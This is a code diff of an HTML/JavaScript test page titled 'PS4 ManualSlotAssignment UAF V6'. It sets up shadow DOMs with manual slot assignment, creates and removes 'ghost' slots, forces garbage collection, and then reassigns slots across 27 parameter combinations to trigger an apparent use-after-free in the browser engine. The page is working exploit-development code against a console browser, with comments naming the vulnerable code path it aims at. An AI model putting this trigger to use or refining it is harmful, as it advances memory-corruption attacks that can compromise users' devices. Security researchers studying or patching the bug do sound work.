@@ -3,47 +3,35 @@
 <html>
 <head>
 <meta charset="utf-8">
-<title>PS4 ShadowRoot GC Diagnostic v4</title>
+<title>PS4 ManualSlotAssignment UAF V6</title>
 <style>
-body {
-    font-family: Arial;
-    margin: 12px;
-}
-button {
-    padding: 10px;
-}
+body { font-family: Arial; margin: 12px; }
+button { padding: 10px; }
 pre {
     white-space: pre-wrap;
     overflow-wrap: anywhere;
+    font-size: 13px;
+}
+.case {
+    display: block;
+    position: relative;
+    width: 300px;
+    height: 35px;
+    margin: 2px;
 }
 </style>
 </head>
 <body>
 
-<h3>ShadowRoot GC Retention Diagnostic v4</h3>
-
-<button onclick="runTest()">Run Test</button>
-
+<h3>ManualSlotAssignment UAF V6</h3>
+<button onclick="runTest()">RUN ALL 27 TESTS</button>
 <pre id="out">Ready.</pre>
 <div id="stage"></div>
 
 <script>
 var out = document.getElementById("out");
 var stage = document.getElementById("stage");
-
-var refsA = [];
-var refsB = [];
-
-var finalizedA = 0;
-var finalizedB = 0;
-
-var registryA = new FinalizationRegistry(function(value) {
-    finalizedA++;
-});
-
-var registryB = new FinalizationRegistry(function(value) {
-    finalizedB++;
-});
+var running = false;
 
 function log(s) {
     out.textContent += s + "\n";
@@ -71,114 +59,202 @@ function pressure() {
     for (var j = 0; j < 100; j++) a.push(new Float64Array(1024));
 }
 
-function createGroup(host, refs, registry, count) {
+function createCase(ghosts, pumps, index) {
+    var host = document.createElement("div");
+    host.className = "case";
+    host.style.cssText =
+        "display:block;position:relative;width:300px;height:35px;";
+
+    stage.appendChild(host);
+
     var root = host.attachShadow({
         mode: "open",
         slotAssignment: "manual"
     });
 
-    for (var i = 0; i < count; i++) {
-        var slot = document.createElement("slot");
+    var targetSlot = root.appendChild(
+        document.createElement("slot")
+    );
 
-        root.appendChild(slot);
+    var otherSlot = root.appendChild(
+        document.createElement("slot")
+    );
 
-        // Populate ManualSlotAssignment cache.
-        slot.assignedNodes();
+    var childA = host.appendChild(
+        document.createElement("span")
+    );
 
-        refs.push(new WeakRef(slot));
-        registry.register(slot, i);
+    var childB = host.appendChild(
+        document.createElement("span")
+    );
 
-        root.removeChild(slot);
-        slot = null;
-    }
+    childA.textContent = "A-" + index;
+    childB.textContent = "B-" + index;
 
-    return root;
-}
+    targetSlot.assign(childA);
+    otherSlot.assign(childB);
 
-function countRefs(refs) {
-    var alive = 0;
-    var dead = 0;
+    var refs = [];
 
-    for (var i = 0; i < refs.length; i++) {
-        if (refs[i].deref())
-            alive++;
-        else
-            dead++;
+    // Same ghost-slot insertion/removal pattern as upstream.
+    for (var i = 0; i < ghosts; i++) {
+        var ghost = root.appendChild(
+            document.createElement("slot")
+        );
+
+        refs.push(new WeakRef(ghost));
+        ghost.remove();
+        ghost = null;
     }
 
     return {
-        alive: alive,
-        dead: dead
+        index: index,
+        host: host,
+        root: root,
+        targetSlot: targetSlot,
+        otherSlot: otherSlot,
+        ghosts: ghosts,
+        pumps: pumps,
+        refs: refs
     };
 }
 
+function countDead(refs) {
+    var dead = 0;
+
+    for (var i = 0; i < refs.length; i++) {
+        if (!refs[i].deref())
+            dead++;
+    }
+
+    return dead;
+}
+
+function triggerCase(testCase) {
+    var target = testCase.targetSlot;
+    var host = testCase.host;
+
+    // Advance WeakHashMap operation counter.
+    for (var i = 0; i < testCase.pumps; i++)
+        target.assignedNodes();
+
+    // Reassignment enters slotManualAssignmentDidChange.
+    // Teardown can revisit the sibling slot.
+    var replacement = host.appendChild(
+        document.createElement("span")
+    );
+
+    replacement.textContent = "replacement-" + testCase.index;
+
+    target.assign(replacement);
+
+    // Match upstream cleanup.
+    host.remove();
+}
+
 async function runTest() {
+    if (running)
+        return;
+
+    running = true;
     out.textContent = "";
     stage.innerHTML = "";
 
-    refsA = [];
-    refsB = [];
+    if (typeof WeakRef !== "function" ||
+        !Element.prototype.attachShadow ||
+        !HTMLSlotElement.prototype.assign) {
+        log("Required APIs unavailable.");
+        running = false;
+        return;
+    }
 
-    finalizedA = 0;
-    finalizedB = 0;
+    var cases = [];
+    var index = 0;
+    var totalGhosts = 0;
 
-    log("Creating Group A: connected host...");
+    log("Building 27 independent cases...");
 
-    var hostA = document.createElement("div");
-    stage.appendChild(hostA);
+    try {
+        for (var ghosts = 20; ghosts <= 100; ghosts += 10) {
+            for (var multiplier = 1; multiplier <= 3; multiplier++) {
+                var pumps = ghosts * multiplier;
 
-    var rootA = createGroup(
-        hostA, refsA, registryA, 512
-    );
+                var item = createCase(
+                    ghosts, pumps, index++
+                );
 
-    log("Group A created.");
+                cases.push(item);
+                totalGhosts += ghosts;
+            }
+        }
+    } catch (e) {
+        log("Setup exception: " + e);
+        running = false;
+        return;
+    }
 
-    log("Creating Group B: disconnected host...");
+    log("Cases: " + cases.length);
+    log("Total ghost slots: " + totalGhosts);
+    log("Forcing layout...");
 
-    var hostB = document.createElement("div");
-    stage.appendChild(hostB);
+    document.body.offsetHeight;
 
-    var rootB = createGroup(
-        hostB, refsB, registryB, 512
-    );
+    log("Waiting for collection...");
+    var round = 0;
+    var allCollected = false;
 
-    stage.removeChild(hostB);
+    while (round < 30) {
+        round++;
 
-    log("Group B host disconnected.");
-    log("Both groups contain 512 removed slots.");
-
-    rootB = null;
-    hostB = null;
-
-    for (var round = 1; round <= 30; round++) {
         gc();
         pressure();
 
-        await sleep(150);
+        await sleep(500);
 
-        var a = countRefs(refsA);
-        var b = countRefs(refsB);
+        var deadTotal = 0;
 
-        log(
-            "Round " + round +
-            "\nA connected: alive " + a.alive +
-            " | dead " + a.dead +
-            " | finalized " + finalizedA +
-            "\nB disconnected: alive " + b.alive +
-            " | dead " + b.dead +
-            " | finalized " + finalizedB
-        );
+        for (var i = 0; i < cases.length; i++)
+            deadTotal += countDead(cases[i].refs);
 
-        if (a.dead === refsA.length &&
-            b.dead === refsB.length) {
-            log("Both groups collected.");
+        log("GC round " + round +
+            " | dead " + deadTotal +
+            "/" + totalGhosts);
+
+        if (deadTotal === totalGhosts) {
+            allCollected = true;
             break;
         }
     }
 
-    log("TEST COMPLETED");
-}
+    log("Collection confirmed: " + allCollected);
 
+    // Leave the observation job before starting the trigger sweep.
+    await sleep(0);
+
+    log("Starting trigger sweep...");
+    log("Every case will attempt reassignment.");
+
+    for (var j = 0; j < cases.length; j++) {
+        var item = cases[j];
+
+        log(
+            "CASE " + item.index +
+            " | ghosts=" + item.ghosts +
+            " | pumps=" + item.pumps
+        );
+
+        try {
+            triggerCase(item);
+            log("Assignment returned.");
+        } catch (e) {
+            log("Exception: " + e);
+        }
+    }
+
+    log("ALL 27 TRIGGERS EXECUTED.");
+    running = false;
+}
 </script>
+
 </body>
 </html>
